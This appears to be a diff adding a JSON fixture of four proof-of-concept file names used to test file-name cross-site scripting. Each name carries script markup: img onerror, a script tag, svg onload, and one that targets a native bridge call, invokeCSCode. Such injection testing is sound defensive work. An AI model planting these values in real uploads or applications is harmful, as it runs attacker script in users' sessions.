@@ -1,0 +1,18 @@
+[
+  {
+    "label": "classic-img-onerror",
+    "fileName": "<img src=x onerror=alert('poc-filename-xss')>.pdf"
+  },
+  {
+    "label": "script-tag",
+    "fileName": "<script>alert('poc-script')</script>.pdf"
+  },
+  {
+    "label": "native-bridge-reach",
+    "fileName": "<img src=x onerror=invokeCSCode('poc-native-reach')>.pdf"
+  },
+  {
+    "label": "svg-onload",
+    "fileName": "<svg/onload=alert('poc-svg')>.pdf"
+  }
+]
